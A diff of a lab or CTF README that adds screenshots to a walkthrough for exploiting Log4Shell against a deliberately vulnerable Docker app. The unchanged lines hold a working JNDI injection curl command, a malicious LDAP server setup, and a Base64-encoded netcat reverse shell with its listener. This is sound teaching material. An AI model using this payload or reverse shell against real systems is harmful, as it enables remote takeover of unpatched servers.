@@ -20,6 +20,11 @@ git clone https://github.com/christophetd/log4shell-vulnerable-app
 cd log4shell-vulnerable-app
 sudo docker run --name vulnerable-app --rm -p 8080:8080 ghcr.io/christophetd/log4shell-vulnerable-app
 ```
+
+This is what it will look like after docker run is finished setting up the log4J vulnerable app on your server.
+
+![](https://github.com/richnadeau/Secure-Web-Application-CTF-Nadeau-Notter/blob/main/Screenshots/Log4J/Spring.JPG?raw=true)
+
 You should now be able to connect to this webpage from your kali box with this address `http://address_of_machine:8080/`
 
 This will print an error message. That is because there is currently nothing running through it.
@@ -42,6 +47,10 @@ unzip JNDIExploit.v1.2.zip
 java -jar JNDIExploit-1.2-SNAPSHOT.jar -i your-private-ip -p 8888
 ```
 
+Your Bad LDAP server should now be running on your Kali machine like below
+
+![](https://github.com/richnadeau/Secure-Web-Application-CTF-Nadeau-Notter/blob/main/Screenshots/Log4J/Bad-LDAP.JPG?raw=true)
+
 You can now trigger the exploit by running this following command on Kali:
 
 `curl target-ip-address:8080 -H 'X-Api-Version: ${jndi:ldap://your-private-ip:1389/Basic/Command/Base64/L2Jpbi9zaCB8IG5jIDE5Mi4xNjguMS4xMDEgNDQ0NA==}'`
@@ -51,6 +60,10 @@ You can put in any command you want after the "Base64" part of the URL. You just
 https://www.base64encode.org/
 
 **NOTE:** In the example shown above, I opened up a reverse shell by encoding `/bin/sh | nc 192.168.1.101 4444`. I opened up a listener on my Kali machine using `nc -nlvp 4444` before running the exploit so that I would connect to the target machine using netcat. There are many different ways you can gain access to the box as you can send any remote commands over to the target box that you want as long as they are encoded via Base64.
+
+Below is a screenshot of a successful exploitation of Log4J.
+
+![](https://github.com/richnadeau/Secure-Web-Application-CTF-Nadeau-Notter/blob/main/Screenshots/Log4J/Exploit.JPG?raw=true)
 
 ## Worked Cited
 https://github.com/christophetd/log4shell-vulnerable-app
